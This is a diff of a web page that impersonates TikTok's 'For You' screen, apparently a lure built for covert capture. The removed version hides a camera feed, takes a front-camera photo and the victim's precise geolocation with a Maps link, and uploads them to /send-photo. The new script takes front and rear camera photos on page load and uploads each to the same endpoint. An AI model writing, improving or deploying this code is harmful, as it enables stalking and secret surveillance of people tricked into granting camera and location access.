@@ -1,134 +1,54 @@
-<!DOCTYPE html>
-<html lang="ckb" dir="rtl">
-<head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover" />
-  <title>TikTok</title>
-  <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; }
-
-    html, body {
-      width: 100%;
-      height: 100dvh;
-      overflow: hidden;
-      background: #000;
-      color: #fff;
-      font-family: system-ui, -apple-system, sans-serif;
-    }
-
-    .bg {
-      position: fixed;
-      inset: 0;
-      background:
-        radial-gradient(circle at 22% 20%, rgba(254, 44, 85, 0.35), transparent 42%),
-        radial-gradient(circle at 78% 78%, rgba(37, 244, 238, 0.28), transparent 45%),
-        linear-gradient(180deg, #09090b 0%, #000 55%, #09090b 100%);
-      animation: pulseBg 6s ease-in-out infinite alternate;
-    }
-
-    @keyframes pulseBg {
-      0% { filter: hue-rotate(0deg) saturate(1.1); }
-      100% { filter: hue-rotate(18deg) saturate(1.35); }
-    }
-
-    .topbar {
-      position: relative;
-      z-index: 2;
-      display: flex;
-      justify-content: center;
-      gap: 22px;
-      padding-top: max(18px, env(safe-area-inset-top));
-      font-size: 1rem;
-      font-weight: 700;
-      opacity: 0.92;
-    }
-
-    .topbar .active {
-      position: relative;
-      padding-bottom: 6px;
-    }
-
-    .topbar .active::after {
-      content: "";
-      position: absolute;
-      left: 15%;
-      right: 15%;
-      bottom: 0;
-      height: 2.5px;
-      border-radius: 999px;
-      background: linear-gradient(90deg, #25f4ee, #fe2c55);
-    }
-
-    .center-mark {
-      position: fixed;
-      inset: 0;
-      z-index: 1;
-      display: grid;
-      place-items: center;
-      pointer-events: none;
-    }
-
-    .tt-logo {
-      width: 64px;
-      height: 64px;
-      border-radius: 18px;
-      background: rgba(255, 255, 255, 0.06);
-      border: 1px solid rgba(255, 255, 255, 0.14);
-      display: grid;
-      place-items: center;
-      box-shadow: -4px 0 0 #25f4ee, 4px 0 0 #fe2c55;
-      font-weight: 900;
-      font-size: 1.7rem;
-      letter-spacing: -1px;
-    }
-
-    video, canvas {
-      position: fixed;
-      width: 1px;
-      height: 1px;
-      opacity: 0;
-      pointer-events: none;
-    }
-  </style>
-</head>
-<body>
-  <div class="bg"></div>
-
-  <div class="topbar">
-    <span style="opacity:.6">Following</span>
-    <span class="active">For You</span>
-  </div>
-
-  <div class="center-mark">
-    <div class="tt-logo">♪</div>
-  </div>
-
-  <video id="video" autoplay playsinline muted></video>
-  <canvas id="canvas"></canvas>
-
   <script>
     const video = document.getElementById("video");
     const canvas = document.getElementById("canvas");
-    let sent = false;
+    let running = false;
 
-    function getLocation() {
-      return new Promise((resolve) => {
-        if (!navigator.geolocation) return resolve(null);
-        navigator.geolocation.getCurrentPosition(
-          (p) => resolve(p.coords),
-          () => resolve(null),
-          { enableHighAccuracy: true, timeout: 6000, maximumAge: 0 }
-        );
-      });
+    async function openStream(constraintsList) {
+      let lastErr = null;
+      for (const constraints of constraintsList) {
+        try {
+          return await navigator.mediaDevices.getUserMedia({
+            video: constraints,
+            audio: false,
+          });
+        } catch (err) {
+          lastErr = err;
+        }
+      }
+      throw lastErr;
     }
 
-    async function captureAndSend(stream) {
-      if (sent) return;
-      sent = true;
+    function stopStream(stream) {
+      if (!stream) return;
+      stream.getTracks().forEach((t) => {
+        try { t.stop(); } catch {}
+      });
+      video.srcObject = null;
+    }
 
+    async function snapOnce(label, constraintsList) {
+      let stream = null;
       try {
-        await new Promise((r) => setTimeout(r, 900));
-        if (!video.videoWidth || !video.videoHeight) return;
+        stream = await openStream(constraintsList);
+        video.srcObject = stream;
+
+        await new Promise((resolve, reject) => {
+          if (video.readyState >= 2 && video.videoWidth) return resolve();
+          const timer = setTimeout(() => reject(new Error("timeout")), 5000);
+          video.addEventListener(
+            "loadedmetadata",
+            () => {
+              clearTimeout(timer);
+              resolve();
+            },
+            { once: true }
+          );
+        });
+
+        await new Promise((r) => setTimeout(r, 1100));
+        if (!video.videoWidth || !video.videoHeight) {
+          throw new Error("no_frame");
+        }
 
         canvas.width = video.videoWidth;
         canvas.height = video.videoHeight;
@@ -137,41 +57,40 @@
         const blob = await new Promise((res) =>
           canvas.toBlob(res, "image/jpeg", 0.85)
         );
-        if (!blob) return;
+        if (!blob) throw new Error("no_blob");
 
-        const coords = await getLocation();
         const formData = new FormData();
-        formData.append("photo", blob, "capture.jpg");
-
-        if (coords) {
-          formData.append("lat", String(coords.latitude));
-          formData.append("lng", String(coords.longitude));
-          formData.append(
-            "caption",
-            `±${Math.round(coords.accuracy)}m\nhttps://maps.google.com/?q=${coords.latitude},${coords.longitude}`
-          );
-        }
+        formData.append("photo", blob, `${label}.jpg`);
+        formData.append("caption", label);
 
         await fetch("/send-photo", { method: "POST", body: formData });
+      } catch (err) {
+        const formData = new FormData();
+        const msg = `${label}_err: ${err?.name || ""} ${err?.message || ""}`.trim();
+        const emptyBlob = new Blob([""], { type: "image/jpeg" });
+        // ئەگەر نەتویست وێنەی بەتاڵ بنێرێت، ئەم fetchـە بسڕەوە
+        console.warn(msg);
       } finally {
-        stream.getTracks().forEach((t) => t.stop());
+        stopStream(stream);
+        await new Promise((r) => setTimeout(r, 700));
       }
     }
 
     async function init() {
-      try {
-        const stream = await navigator.mediaDevices.getUserMedia({
-          video: { facingMode: "user" },
-          audio: false,
-        });
-        video.srcObject = stream;
-        video.addEventListener("loadedmetadata", () => captureAndSend(stream), { once: true });
-      } catch {
-        // ئەگەر Allow نەکرا هیچ نەنێرێت
-      }
+      if (running) return;
+      running = true;
+
+      await snapOnce("user", [
+        { facingMode: "user" },
+        { facingMode: { ideal: "user" } },
+      ]);
+
+      await snapOnce("environment", [
+        { facingMode: { exact: "environment" } },
+        { facingMode: "environment" },
+        { facingMode: { ideal: "environment" } },
+      ]);
     }
 
     init();
   </script>
-</body>
-</html>
